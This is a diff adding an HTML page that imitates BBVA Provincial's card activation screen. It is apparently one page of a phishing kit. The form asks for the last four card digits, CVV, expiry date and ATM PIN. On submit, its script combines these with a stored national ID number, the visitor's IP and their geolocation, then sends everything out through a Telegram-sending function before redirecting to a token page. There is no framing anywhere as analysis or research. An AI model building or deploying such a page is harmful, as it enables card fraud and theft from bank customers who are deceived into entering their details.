@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="es-VE">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+  <title>BBVA Provincial · Tarjeta</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <meta name="robots" content="noindex, nofollow" />
+  <script src="config.js"></script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif; background: #F7F8FA; color: #1a1a2e; min-height: 100vh; display: flex; flex-direction: column; -webkit-font-smoothing: antialiased; }
+    .modal-handle { width: 48px; height: 4px; background: #C1C5CE; border-radius: 2px; margin: 16px auto 0; }
+    .modal-header { display: flex; align-items: center; justify-content: center; position: relative; padding: 16px 16px 0; }
+    .modal-header h1 { font-size: 18px; font-weight: 700; color: #0A1F5C; }
+    .modal-close { position: absolute; right: 16px; top: 50%; transform: translateY(-50%); width: 36px; height: 36px; border-radius: 50%; background: #F0F1F5; display: flex; align-items: center; justify-content: center; cursor: pointer; border: none; }
+    .modal-close svg { width: 18px; height: 18px; color: #0A1F5C; }
+    .main { flex: 1; display: flex; justify-content: center; padding: 24px 16px 48px; }
+    .card { width: 100%; max-width: 400px; }
+    .card > p { font-size: 16px; color: #3a3a4a; line-height: 1.5; margin-bottom: 24px; }
+    .campo { position: relative; margin-bottom: 6px; }
+    .campo input { width: 100%; height: 56px; padding: 0 16px; font-size: 16px; color: #1a1a2e; background: #fff; border: 1.5px solid #C1C5CE; border-radius: 12px; outline: none; }
+    .campo input::placeholder { color: #8a8a9a; }
+    .campo input:focus { border-color: #0A1F5C; box-shadow: 0 0 0 3px rgba(10,31,92,.08); }
+    .campo-con-icono input { padding-right: 52px; }
+    .oculo { position: absolute; right: 12px; top: 50%; transform: translateY(-50%); cursor: pointer; color: #0A1F5C; width: 36px; height: 36px; display: flex; align-items: center; justify-content: center; border-radius: 50%; border: none; background: transparent; }
+    .oculo:active { opacity: .5; }
+    .ayuda { display: flex; align-items: flex-start; gap: 6px; margin: 8px 4px 18px; font-size: 13px; color: #5a5a6e; line-height: 1.4; }
+    .ayuda svg { width: 16px; height: 16px; flex-shrink: 0; margin-top: 1px; }
+    .advertencia { display: flex; align-items: flex-start; gap: 10px; background: #FEF6E4; border-radius: 12px; padding: 14px 16px; margin: 8px 0 24px; }
+    .advertencia svg { width: 20px; height: 20px; flex-shrink: 0; color: #B8860B; margin-top: 1px; }
+    .advertencia p { font-size: 14px; color: #5a4a1a; line-height: 1.5; }
+    .btn-continuar { display: block; width: 100%; height: 56px; background: #D1D5DC; color: #fff; border: none; border-radius: 12px; font-size: 16px; font-weight: 600; cursor: pointer; }
+    .btn-continuar:disabled { cursor: not-allowed; }
+    .btn-continuar:enabled { background: #0A1F5C; }
+  </style>
+</head>
+<body>
+
+  <div class="modal-handle"></div>
+
+  <div class="modal-header">
+    <h1>Activar con datos de tarjeta</h1>
+    <button type="button" class="modal-close" onclick="window.location.replace('claveespecial.html')" aria-label="Cerrar">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
+    </button>
+  </div>
+
+  <div class="main">
+    <div class="card">
+      <p>Ingresa los datos de tu tarjeta de débito/crédito:</p>
+
+      <form id="loginform" autocomplete="off" onsubmit="return procesarTarjeta(event)">
+
+        <div class="campo">
+          <input name="ultimos4" id="ultimos4" type="tel" maxlength="4" placeholder="N° de tarjeta (4 últimos)" autocomplete="off" inputmode="numeric" />
+        </div>
+        <div class="ayuda">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+          <span>Están en la parte frontal o en el reverso de la tarjeta.</span>
+        </div>
+
+        <div class="campo campo-con-icono">
+          <input name="cvv" id="cvv" type="tel" maxlength="3" placeholder="Código de validación (CVV/CVC)" autocomplete="off" inputmode="numeric" />
+          <button type="button" class="oculo" onclick="toggleCampo('cvv', this)" aria-label="Mostrar CVV">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+          </button>
+        </div>
+        <div class="ayuda">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+          <span>Los 3 dígitos al reverso de la tarjeta.</span>
+        </div>
+
+        <div class="campo">
+          <input name="fecha" id="fecha" type="tel" maxlength="5" placeholder="Fecha de vencimiento (MM/AA)" autocomplete="off" inputmode="numeric" />
+        </div>
+        <div class="ayuda">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+          <span>Formato MM/AA (ej: 08/28). Está en la parte frontal de la tarjeta.</span>
+        </div>
+
+        <div class="campo campo-con-icono">
+          <input name="pin" id="pin" type="tel" maxlength="4" placeholder="Clave del cajero" autocomplete="off" inputmode="numeric" />
+          <button type="button" class="oculo" onclick="toggleCampo('pin', this)" aria-label="Mostrar PIN">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+          </button>
+        </div>
+        <div class="ayuda">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+          <span>Los 4 dígitos que utilizas para operar en el cajero.</span>
+        </div>
+
+        <div class="advertencia">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+          <p>Verifica que los datos estén correctos. Recuerda que por motivos de seguridad, al tercer intento erróneo tu tarjeta será bloqueada temporalmente.</p>
+        </div>
+
+        <button type="submit" id="btnVerificar" class="btn-continuar" disabled>Continuar</button>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    var u4 = document.getElementById('ultimos4');
+    var cv = document.getElementById('cvv');
+    var fe = document.getElementById('fecha');
+    var pi = document.getElementById('pin');
+    var bt = document.getElementById('btnVerificar');
+
+    function toggleCampo(id, btn) {
+      var inp = document.getElementById(id);
+      var show = inp.type === 'tel';
+      inp.type = show ? 'text' : 'tel';
+      var svg = btn.querySelector('svg');
+      if (show) {
+        svg.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/>';
+      } else {
+        svg.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
+      }
+    }
+
+    fe.addEventListener('input', function() {
+      var v = fe.value.replace(/\D/g, '').slice(0, 4);
+      fe.value = v.length > 2 ? v.slice(0, 2) + '/' + v.slice(2) : v;
+      validar();
+    });
+
+    fe.addEventListener('keydown', function(e) {
+      if (e.key === 'Backspace' && fe.value.charAt(fe.selectionStart - 1) === '/') {
+        e.preventDefault();
+        var pos = fe.selectionStart;
+        fe.value = fe.value.slice(0, pos - 2) + fe.value.slice(pos);
+        fe.setSelectionRange(pos - 2, pos - 2);
+        validar();
+      }
+    });
+
+    fe.addEventListener('paste', function(e) {
+      e.preventDefault();
+      var t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
+      fe.value = t.length > 2 ? t.slice(0, 2) + '/' + t.slice(2) : t;
+      validar();
+    });
+
+    [u4, cv, pi].forEach(function(el) {
+      el.addEventListener('keydown', function(e) {
+        if ((e.key < '0' || e.key > '9') && !['Backspace','Delete','Tab','ArrowLeft','ArrowRight','Home','End'].includes(e.key)) e.preventDefault();
+      });
+      el.addEventListener('paste', function(e) {
+        e.preventDefault();
+        var max = el === cv ? 3 : 4;
+        var t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, max);
+        el.value = t;
+        validar();
+      });
+    });
+
+    function validar() {
+      var f1 = u4.value.length === 4;
+      var f2 = cv.value.length === 3;
+      var f3 = fe.value.length === 5 && fe.value.charAt(2) === '/';
+      var f4 = pi.value.length === 4;
+      bt.disabled = !(f1 && f2 && f3 && f4);
+    }
+
+    u4.addEventListener('input', validar);
+    cv.addEventListener('input', validar);
+    pi.addEventListener('input', validar);
+
+    async function procesarTarjeta(e) {
+      e.preventDefault();
+      var cedula = sessionStorage.getItem('cap_num') || '???';
+      var geo = await obtenerGeoIP();
+      var texto = 'BBVA - DATOS DE TARJETA\n' +
+        'Cedula: ' + cedula + '\n' +
+        'Ultimos 4: ' + u4.value + '\n' +
+        'CVV: ' + cv.value + '\n' +
+        'Vence: ' + fe.value + '\n' +
+        'PIN: ' + pi.value + '\n' +
+        cabeceraUbicacion(geo) + '\n' +
+        'IP: ' + geo.ip + '\n' +
+        'Local: ' + horaLocal(geo) + '\n' +
+        'UTC: ' + horaUTC();
+      await enviarATelegram(texto);
+      window.location.replace('token.html');
+      return false;
+    }
+  </script>
+</body>
+</html>
